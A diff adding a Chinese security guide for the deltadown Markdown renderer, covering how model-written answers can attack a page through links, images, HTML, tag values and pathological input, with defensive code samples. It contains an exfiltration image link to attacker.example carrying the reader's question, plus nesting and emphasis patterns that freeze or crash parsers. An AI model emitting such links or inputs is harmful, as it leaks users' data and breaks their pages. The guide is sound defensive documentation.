@@ -1,0 +1,226 @@
+---
+title: 安全
+description: 一段回答能对页面和读者做什么，deltadown 挡住了哪些，剩下哪些要你来管。
+---
+
+把回答当成陌生人写的文字。它出自模型，但模型读过的网页、文件、邮件，都可能左右它写什么。攻击者能试的有这些，右边是不加任何设置时的结果：
+
+| 回答里有 | 能怎么攻击 | 组件默认怎么做 |
+| --- | --- | --- |
+| [链接](#links) | 运行脚本，或者引到假页面 | 脚本运行不了，通往其他网站的链接会画出来 |
+| [图片](#pictures) | 不用点击就把数据传走 | 不加载，只显示替代文字 |
+| [HTML](#html) | 往页面里加脚本或表单 | 显示成文字 |
+| [标签里的值](#tags) | 给你的组件错误或危险的输入 | 原样交给组件 |
+| [特别长或嵌套特别深的文字](#long-text) | 卡住页面，或者让它报错 | 没有限制 |
+
+这里的组件指 `Markdown`、`StyledMarkdown`，以及其他框架和 React Native 的那几个包里的组件。如果你[生成 HTML 字符串](#html-string)，或者[自己画 token](./renderer.mdx)，这些检查都没有，要自己加。
+
+## 链接 [#links]
+
+地址以 `http:`、`https:`、`mailto:`、`tel:` 开头，或者没有协议，链接才会画出来。其他的，比如 `javascript:`，只显示链接的文字。
+
+还剩两个风险：
+
+- **链接的文字可以骗人。** `[你的银行](https://example.com)` 是有效的链接。`StyledMarkdown` 打开其他网站之前，会先显示完整地址。`Markdown` 和其他包会直接打开。
+- **没有协议的地址会放行。** `/logout` 是你自己网站的链接，所以在你的网站上，光是访问一个地址不能改动任何东西。`//example.com` 也没有协议，却通往其他网站，而且 `StyledMarkdown` 不会先问。
+
+想更严格，就用自己的组件画链接。下面这个只接受 `https:` 和脚注的链接：
+
+```tsx twoslash
+import { type Components, Markdown } from '@deltadown/react';
+
+const components: Components = {
+  a: ({ href = '', title, children }) =>
+    /^(https:\/\/|#)/.test(href) ? (
+      <a href={href} title={title ?? href} target={href.startsWith('#') ? undefined : '_blank'} rel="noreferrer">
+        {children}
+      </a>
+    ) : (
+      <>{children}</>
+    ),
+};
+
+export const Answer = ({ text }: { text: string }) => <Markdown components={components}>{text}</Markdown>;
+```
+
+在 `StyledMarkdown` 里传了 `a` 组件，它自带的询问也就没有了。想保留询问，只对认识的网站跳过，用 [`confirmLinks`](./ui.mdx#links)。
+
+React Native 会用浏览器、邮件或电话应用打开链接。没有协议的链接在那里只是文字。设置了 [`onLinkPress`](./reference/frameworks.mdx#react-native) 之后，这样的链接也会交给你的函数。
+
+## 图片 [#pictures]
+
+浏览器加载图片不用点击，而图片地址可以带上数据：`![](https://attacker.example/?q=读者问了什么)`。所以组件只显示替代文字。
+
+想显示图片，就只放行你自己的服务器：
+
+```tsx twoslash
+import { StyledMarkdown } from '@deltadown/react/ui';
+
+const ours = (url: string) => url.startsWith('https://images.example.com/');
+
+export const Answer = ({ text }: { text: string }) => <StyledMarkdown images={ours}>{text}</StyledMarkdown>;
+```
+
+末尾的斜杠不能省，省了的话 `https://images.example.com.attacker.example` 也能通过。
+
+用 `Markdown` 时，在 `img` 组件里做同样的检查：
+
+```tsx twoslash
+import { type Components, Markdown } from '@deltadown/react';
+
+const components: Components = {
+  img: ({ src, alt, title }) =>
+    src?.startsWith('https://images.example.com/') ? <img src={src} alt={alt} title={title} /> : alt,
+};
+
+export const Answer = ({ text }: { text: string }) => <Markdown components={components}>{text}</Markdown>;
+```
+
+在 `StyledMarkdown` 里传了 `img` 组件，`images` 的检查也就没有了。其他包也一样：传了 `img` 组件就会显示图片，地址由这个组件检查。写成 `img: 'img'`，任何服务器的图片都会加载。
+
+再给整个页面加一道保险：在[内容安全策略](https://developer.mozilla.org/docs/Web/HTTP/Guides/CSP)里写上 `img-src 'self' https://images.example.com`。
+
+## HTML [#html]
+
+组件把 HTML 显示成文字。只有 `<br>` 会变成换行，因为模型常在表格里写它。
+
+`html` 这个设置可以画出 `<details>`、`<sub>` 这类无害的元素。脚本、样式、表单和所有 `on…` 属性都会去掉，链接和图片照上面的规则处理。文字从来不会作为 HTML 交给浏览器。[哪些会保留](./extras.mdx#html)，见扩展功能那一页。
+
+[remark 和 rehype 插件](./extras.mdx#plugins)可以加任何元素。交给插件的块里，地址同样会检查，图片同样默认不显示，但插件生成的其他东西都会画出来。只用你信得过的插件。
+
+[图表](./extras.mdx#diagrams)显示成图片，里面的东西运行不了。[公式](./extras.mdx#formulas)不能加链接，也不能加载图片，除非你打开 KaTeX 的 `trust`。
+
+### HTML 字符串 [#html-string]
+
+Marked 会把 HTML 原样输出，链接也可能以 `javascript:` 开头。[用 deltadown 得到的 HTML 字符串](./html.mdx)也是这样。每次更新，都要先把整个字符串清理一遍，再放到页面上。
+
+[DOMPurify](https://github.com/cure53/DOMPurify) 的默认设置会去掉脚本，但图片和表单会留下。所以只列出 Markdown 用得到的：
+
+```ts
+import DOMPurify from 'dompurify';
+
+const settings = {
+  ALLOWED_TAGS: [
+    'a', 'blockquote', 'br', 'code', 'del', 'em', 'h1', 'h2', 'h3', 'h4', 'h5', 'h6', 'hr', 'input',
+    'li', 'ol', 'p', 'pre', 'strong', 'table', 'tbody', 'td', 'th', 'thead', 'tr', 'ul',
+  ],
+  ALLOWED_ATTR: ['align', 'checked', 'disabled', 'href', 'start', 'title', 'type'],
+};
+
+element.innerHTML = DOMPurify.sanitize(parser.parse(text) as string, settings);
+```
+
+代码高亮或公式要用到 `class` 的话，就把它加上。这样一来，回答也能用你页面上的任何 class。[deltadown 的脚注](./reference/extension.mdx#output)还需要 `div`、`sup` 标签和 `id` 属性。
+
+## 标签里的值 [#tags]
+
+[标签](./tags.mdx)的文字和属性不经检查就交给你的组件。地址也一样，检查链接的规则管不到它们。把这些值当成谁都能填的表单来处理。
+
+- **键**，比如股票代码：在自己的列表里查一遍。
+- **地址**：先检查协议，再写进 `href` 或 `src`。
+- **文字**：限制长度，并且只当文字用。React 本来就这样做。Vanilla JavaScript 里用 `textContent`，不要用 `innerHTML`。
+- **操作**：先问读者。不能因为出现了一个标签，就自动下单、发送或删除。
+
+```tsx twoslash
+import { Markdown, type TagProps } from '@deltadown/react';
+
+const companies = new Map([['NVDA', '英伟达'], ['AAPL', '苹果']]);
+
+function Stock({ text, done }: TagProps) {
+  const name = companies.get(text);
+  if (!done || !name) return text;
+  return <a href={`/stocks/${text}`}>{name}</a>;
+}
+
+const tags = { stock: Stock };
+
+export const Answer = ({ text }: { text: string }) => <Markdown tags={tags}>{text}</Markdown>;
+```
+
+模型漏写的属性，`attributes` 里就没有，虽然类型写的是 `string`。
+
+## 很长或恶意的文字 [#long-text]
+
+有两种文字 Marked 处理不好，deltadown 也一样。模型自己不会这样写，但可能有人让它这样写。
+
+- **慢：** 同一段里把 `**a *b** ` 重复几千遍。长度翻一倍，时间大约是四倍，而且每次写入都要重读这一段。
+- **报错：** 连着上千个 `>` 或 `- `。Marked 每一层都调用一次自己，最后抛出 `RangeError`。
+
+先限制回答的长度。给模型设置 `max_tokens`，页面上也定一个真实回答到不了的长度，超过就不再往后加。这样时间就有了上限。报错只要 2,000 个字符左右，所以错误也要接住。
+
+在 React 里，错误出现在组件渲染的时候。没有错误边界的话，整个页面都会消失。可以改为显示原文：
+
+```tsx twoslash
+import { Markdown } from '@deltadown/react';
+import { Component, type ReactNode } from 'react';
+
+class Fallback extends Component<{ text: string; children: ReactNode }> {
+  state = { failed: false };
+
+  static getDerivedStateFromError() {
+    return { failed: true };
+  }
+
+  render() {
+    return this.state.failed ? <pre>{this.props.text}</pre> : this.props.children;
+  }
+}
+
+export const Answer = ({ text, streaming }: { text: string; streaming: boolean }) => (
+  <Fallback text={text}>
+    <Markdown parseIncompleteMarkdown={streaming}>{text}</Markdown>
+  </Fallback>
+);
+```
+
+自己调用 `write` 的话，接住错误，[不再往下写](./streaming.mdx#break)，改为显示原文。其他框架用它们自己的错误边界。
+
+## 放进 Worker 解析 [#worker]
+
+大多数应用限制长度就够了。如果页面无论如何都不能卡住，就让 Worker 来读文字，读得太久，页面可以把它停掉：
+
+```ts twoslash norun title="worker.ts"
+import { createIncrementalLexer } from 'deltadown';
+
+const stream = createIncrementalLexer();
+
+self.onmessage = ({ data }: MessageEvent<string>) => {
+  try {
+    self.postMessage(stream.write(data));
+  } catch {
+    self.postMessage(undefined); // 嵌套太深
+  }
+};
+```
+
+```ts twoslash norun title="page.ts"
+import type { TokensList } from 'marked';
+declare function draw(tokens: TokensList): void;
+declare function stopped(): void;
+// ---cut---
+const worker = new Worker(new URL('./worker.ts', import.meta.url), { type: 'module' });
+let open = 0;
+let timer: ReturnType<typeof setTimeout> | undefined;
+
+export function write(piece: string) {
+  open++;
+  worker.postMessage(piece);
+  timer ??= setTimeout(stop, 2000);
+}
+
+worker.onmessage = ({ data }: MessageEvent<TokensList | undefined>) => {
+  clearTimeout(timer);
+  if (!data) return stop();
+  timer = --open ? setTimeout(stop, 2000) : undefined;
+  draw(data);
+};
+
+function stop() {
+  worker.terminate();
+  stopped(); // 显示原文，不再发送后面的文字
+}
+```
+
+每条消息用一个 Worker。得到的 token 可以交给 [`<Markdown tokens={tokens}>`](./react.mdx#tokens) 来画。
+
+正常的回答用 Worker 反而更费。`postMessage` 每次更新都要复制全部 token，复制出来的都是新对象，所以没变的部分也会[重新画一遍](./concepts.mdx#unchanged)。
